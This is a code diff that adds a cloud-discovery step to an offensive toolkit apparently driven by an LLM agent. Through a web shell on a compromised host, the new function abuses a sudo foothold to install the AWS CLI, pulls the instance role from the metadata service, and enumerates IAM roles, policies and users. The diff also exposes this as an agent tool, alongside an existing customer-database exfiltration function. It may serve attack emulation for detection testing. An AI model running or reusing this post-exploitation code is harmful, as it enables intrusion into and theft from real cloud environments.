@@ -199,6 +199,47 @@ export async function exfiltrateCustomerDb() {
   return { ok: res.ok, loot: res.output };
 }
 
+// ---- cloud discovery: IAM enumeration with the stolen instance role ---------
+
+/**
+ * Enumerate AWS IAM from the compromised host using the EC2 instance role.
+ * Installs the AWS CLI via the tomcat passwordless-sudo foothold, then runs
+ * sts/iam calls; the CLI auto-loads the instance role's temporary credentials
+ * from IMDS (169.254.169.254). On a least-privilege role the iam:* calls return
+ * AccessDenied — that is still a real, CloudTrail-logged recon attempt (and a
+ * Cortex Cloud signal); sts:GetCallerIdentity always succeeds and confirms the
+ * assumed-role identity. MITRE T1580 (Cloud Infrastructure Discovery),
+ * T1087.004 (Cloud Account Discovery), T1069.003 (Cloud Groups).
+ */
+export async function enumerateCloudIam() {
+  const region = process.env.AWS_REGION || "ap-southeast-1";
+  // The instance's role name is read straight from IMDS (used to scope the
+  // per-role lookups). $R is resolved inside each shell invocation.
+  const roleFromImds =
+    'R=$(curl -s -m3 http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null)';
+  const steps = [
+    ["install aws cli",
+      'command -v aws >/dev/null 2>&1 || sudo DEBIAN_FRONTEND=noninteractive apt-get -y install awscli >/dev/null 2>&1; aws --version 2>&1'],
+    ["sts get-caller-identity",
+      `AWS_DEFAULT_REGION=${region} aws sts get-caller-identity 2>&1`],
+    ["iam list-roles",
+      `AWS_DEFAULT_REGION=${region} aws iam list-roles --max-items 20 2>&1 | head -40`],
+    ["iam list-attached-role-policies",
+      `${roleFromImds}; echo "role: $R"; AWS_DEFAULT_REGION=${region} aws iam list-attached-role-policies --role-name "$R" 2>&1`],
+    ["iam get-role",
+      `${roleFromImds}; AWS_DEFAULT_REGION=${region} aws iam get-role --role-name "$R" 2>&1`],
+    ["iam list-instance-profiles",
+      `AWS_DEFAULT_REGION=${region} aws iam list-instance-profiles --max-items 10 2>&1 | head -20`],
+    ["iam list-users",
+      `AWS_DEFAULT_REGION=${region} aws iam list-users --max-items 10 2>&1 | head -20`],
+  ];
+  const results = {};
+  for (const [label, cmd] of steps) {
+    results[label] = (await runWebshell(cmd)).output;
+  }
+  return results;
+}
+
 // ---- Tool-Runner wrappers (the LLM-facing surface) --------------------------
 
 export const agentTools = [
@@ -242,6 +283,14 @@ export const agentTools = [
       const r = await exfiltrateCustomerDb();
       return r.loot || "(no data returned)";
     },
+  }),
+
+  betaZodTool({
+    name: "enumerate_cloud_iam",
+    description:
+      "Cloud discovery. From the compromised host, enumerate AWS IAM (caller identity, roles, attached role policies, instance profiles, users) using the EC2 instance role auto-loaded from IMDS. Installs the AWS CLI if missing (via the tomcat sudo foothold). Call after code execution. Returns the CLI output — AccessDenied on a least-privilege role is expected and is still useful, logged recon.",
+    inputSchema: z.object({}),
+    run: async () => JSON.stringify(await enumerateCloudIam()),
   }),
 
   betaZodTool({
